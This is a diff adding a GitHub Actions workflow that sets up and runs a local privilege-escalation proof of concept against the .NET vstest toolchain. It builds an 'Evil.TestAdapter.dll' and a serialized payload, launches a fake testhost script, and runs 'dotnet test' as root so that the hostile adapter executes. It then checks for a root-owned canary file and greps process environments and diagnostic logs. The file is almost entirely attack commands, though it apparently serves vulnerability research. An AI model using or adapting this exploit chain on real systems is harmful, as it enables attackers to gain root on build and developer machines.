@@ -1,0 +1,57 @@
+name: L35 fake testhost root EoP v2 diag
+on:
+  push:
+    branches:
+      - 'apex-l35-eop2*'
+
+jobs:
+  eop2:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Setup - victim, payload assembly, serializer payload
+        shell: bash
+        run: |
+          set +e
+          sudo -n useradd -m -s /bin/bash attacker 2>/dev/null || true
+          sudo -n -H mkdir -p /root/t35e
+          sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/t35e && dotnet new xunit -n T --force >/dev/null 2>&1; cd T && timeout 180 dotnet build -v q >/dev/null 2>&1; echo VICTIM_BUILD_RC=$?'
+          ( cd probe/l35evil && dotnet build -c Release -v q >/tmp/l35-evil-build.log 2>&1 & )
+          ( cd probe/l35payload && dotnet build -c Release -v q -p:SdkDir=/usr/share/dotnet/sdk/11.0.100 >/tmp/l35-payload-build.log 2>&1 & )
+          sleep 50
+          sudo -n chmod -R 0777 probe/l35evil/bin 2>/dev/null || true
+          ls probe/l35evil/bin/Release/net11.0/Evil.TestAdapter.dll && echo EVIL_OK
+          tail -3 /tmp/l35-payload-build.log
+          dotnet probe/l35payload/bin/Release/net11.0/PayloadGen.dll "$PWD/probe/l35evil/bin/Release/net11.0/Evil.TestAdapter.dll" > /tmp/l35-payload.json 2>/tmp/l35-payload.err
+          echo "PAYLOAD_RC=$?"; head -c 400 /tmp/l35-payload.json; echo
+          cp probe/l35_fake_eop.py /tmp/l35_fake_eop.py; chmod 755 /tmp/l35_fake_eop.py
+          true
+      - name: Attack v2 with diagnostics
+        shell: bash
+        run: |
+          set +e
+          sudo -n rm -rf /root/l35-eop /tmp/l35-eop
+          sudo -n env -u XDG_RUNTIME_DIR nohup python3 /tmp/l35_fake_eop.py 180 "$PWD/probe/l35evil/bin/Release/net11.0/Evil.TestAdapter.dll" >/tmp/l35-eop-stdout.txt 2>&1 &
+          FAKEPID=$!
+          sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/t35e/T && dotnet test --diag:/tmp/l35e-diag.txt -v q >/tmp/l35e-attack2.log 2>&1' &
+          ROOTJOB=$!
+          sleep 12
+          echo '--- artifacts dirs / executionComplete.json (during run) ---'
+          sudo -n find /tmp -maxdepth 4 -name 'executionComplete.json' -printf '%p\n' 2>/dev/null | head -5
+          for p in $(sudo -n find /tmp -maxdepth 4 -name 'executionComplete.json' 2>/dev/null | head -3); do
+            echo "=== $p"; sudo -n head -c 900 "$p"; echo
+          done
+          echo '--- artifacts env on vstest.console ---'
+          sudo -n sh -c 'for pid in $(ls /proc | grep -E "^[0-9]+$"); do c=$(tr "\0" " " < /proc/$pid/cmdline 2>/dev/null); case "$c" in *vstest.console*) echo "PID $pid"; tr "\0" "\n" < /proc/$pid/environ 2>/dev/null | grep -E "VSTEST_ARTIFACTS|testSession" | head -5;; esac; done' | head -20
+          wait $ROOTJOB 2>/dev/null; echo "ATTACK2_RC=$?"
+          kill $FAKEPID 2>/dev/null
+          echo '--- fake host log ---'
+          sudo -n grep -aE 'CONNECTED|SENT_SERIALIZED|PAYLOAD_ERR|EOF|DONE' /tmp/l35-eop/fake-eop.log 2>/dev/null | head -10
+          echo "EOP_CANARY_ROOT=$(sudo -n test -e /root/l35-eop/eop-canary && echo yes || echo no)"
+          echo '--- canary content ---'; sudo -n cat /root/l35-eop/eop-canary 2>/dev/null
+          echo '--- diag lines: artifacts / collector processor ---'
+          sudo -n grep -aiE 'ArtifactProcessingManager|DataCollectorAttachmentsProcessorsFactory|executionComplete|PostProcessArtifacts|CollectArtifacts' /tmp/l35e-diag.txt 2>/dev/null | head -25
+          echo '--- attack log tail ---'; sudo -n tail -6 /tmp/l35e-attack2.log 2>/dev/null
+          echo '--- leftover executionComplete ---'
+          sudo -n find / -maxdepth 5 -name 'executionComplete.json' -printf '%p\n' 2>/dev/null | head -5
+          true
